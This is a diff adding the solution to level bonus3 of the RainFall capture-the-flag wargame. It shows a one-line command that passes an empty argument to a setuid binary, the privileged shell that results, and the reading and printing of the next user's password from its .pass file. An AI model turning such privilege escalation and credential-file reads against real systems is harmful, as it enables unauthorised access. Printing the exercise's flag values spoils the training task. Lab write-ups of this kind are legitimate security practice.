@@ -84,3 +84,13 @@ End of assembler dump.
 53a4a712787f40ec66c3c26c1f4b164dcad5552b038bb0addd69bf5bf6fa8e77
 
 == 65
+
+``` bash
+bonus3@RainFall:~$ ./bonus3 "$(python2 -c 'import sys; sys.stdout.write("\0")')"
+$ id
+uid=2013(bonus3) gid=2013(bonus3) euid=2014(end) egid=100(users) groups=2014(end),100(users),2013(bonus3)
+$ pwd      
+/home/user/bonus3
+$ cat /home/user/end/.pass
+3321b6f81659f9a71c76616f606e4b50189cecfea611393d5d649f75e157353c
+```
